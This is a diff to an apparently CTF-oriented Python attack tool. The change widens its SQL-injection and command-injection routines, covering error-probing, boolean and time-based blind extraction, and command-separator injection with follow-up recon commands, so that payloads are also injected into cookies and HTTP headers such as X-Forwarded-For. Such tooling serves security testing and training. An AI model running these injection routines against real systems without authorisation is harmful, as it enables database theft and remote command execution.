@@ -97,8 +97,18 @@ def make_client(via_caido: bool = False, timeout: float = 15) -> httpx.AsyncClie
 
 async def send_request(client: httpx.AsyncClient, url: str, method: str = "GET",
                         data: str | None = None, headers: dict | None = None,
-                        cookie: str | None = None, timeout: float = 15) -> tuple[httpx.Response | None, float, str | None]:
+                        cookie: str | None = None, timeout: float = 15,
+                        payload: str | None = None) -> tuple[httpx.Response | None, float, str | None]:
     hdrs = dict(headers or {})
+    # Point d'injection libre : si l'appelant passe le payload utilisé pour
+    # cette requête, on remplace {PAYLOAD} AUSSI dans le cookie et dans chaque
+    # en-tête -- la cible du payload n'est plus limitée à l'URL/au corps POST
+    # (ex: SQLi/commande/LFI dans un cookie ou un en-tête comme
+    # X-Forwarded-For). url/data sont déjà substitués par l'appelant.
+    if payload is not None:
+        hdrs = {k: (v.replace("{PAYLOAD}", payload) if isinstance(v, str) else v) for k, v in hdrs.items()}
+        if cookie:
+            cookie = cookie.replace("{PAYLOAD}", payload)
     if cookie:
         hdrs["Cookie"] = cookie
     start = time.monotonic()
@@ -169,7 +179,7 @@ async def sqli_auto_detect(
         probe_payload = base_value + "'"
         url = url_template.replace("{PAYLOAD}", probe_payload)
         data = data_template.replace("{PAYLOAD}", probe_payload) if data_template else None
-        resp, _, _ = await send_request(client, url, method, data, headers, cookie, request_timeout)
+        resp, _, _ = await send_request(client, url, method, data, headers, cookie, request_timeout, payload=probe_payload)
         if resp is not None:
             m = SQL_ERROR_SIGNATURES.search(resp.text)
             if m:
@@ -189,8 +199,8 @@ async def sqli_auto_detect(
             url_f = url_template.replace("{PAYLOAD}", false_payload)
             data_t = data_template.replace("{PAYLOAD}", true_payload) if data_template else None
             data_f = data_template.replace("{PAYLOAD}", false_payload) if data_template else None
-            resp_t, _, err_t = await send_request(client, url_t, method, data_t, headers, cookie, request_timeout)
-            resp_f, _, err_f = await send_request(client, url_f, method, data_f, headers, cookie, request_timeout)
+            resp_t, _, err_t = await send_request(client, url_t, method, data_t, headers, cookie, request_timeout, payload=true_payload)
+            resp_f, _, err_f = await send_request(client, url_f, method, data_f, headers, cookie, request_timeout, payload=false_payload)
             if resp_t is None or resp_f is None:
                 attempts.append({"wrapper": name, "note": f"erreur réseau: {err_t or err_f}"})
                 continue
@@ -269,7 +279,7 @@ async def blind_extract(
         url = url_template.replace("{PAYLOAD}", payload)
         data = data_template.replace("{PAYLOAD}", payload) if data_template else None
         async with make_client(via_caido, timeout=request_timeout) as client:
-            resp, elapsed, err = await send_request(client, url, method, data, headers, cookie, request_timeout)
+            resp, elapsed, err = await send_request(client, url, method, data, headers, cookie, request_timeout, payload=payload)
         progress.requests_sent += 1
         if err and oracle.mode != "time":
             return False
@@ -584,7 +594,7 @@ async def cmdi_auto_detect(
             payload = base_value + sep.format(cmd=f"echo {marker}")
             url = url_template.replace("{PAYLOAD}", payload)
             data = data_template.replace("{PAYLOAD}", payload) if data_template else None
-            resp, _, err = await send_request(client, url, method, data, headers, cookie, request_timeout)
+            resp, _, err = await send_request(client, url, method, data, headers, cookie, request_timeout, payload=payload)
             found = marker in resp.text if resp is not None else False
             attempts.append({"separator": sep, "marker_found": found,
                               "status": resp.status_code if resp else None, "error": err})
@@ -594,7 +604,7 @@ async def cmdi_auto_detect(
                     p = base_value + sep.format(cmd=cmd)
                     u = url_template.replace("{PAYLOAD}", p)
                     d = data_template.replace("{PAYLOAD}", p) if data_template else None
-                    r, _, _ = await send_request(client, u, method, d, headers, cookie, request_timeout)
+                    r, _, _ = await send_request(client, u, method, d, headers, cookie, request_timeout, payload=p)
                     if r is not None:
                         found_hints = find_flag_hints(r.text)
                         recon.append({"cmd": cmd, "status": r.status_code, "output_excerpt": r.text[:500],
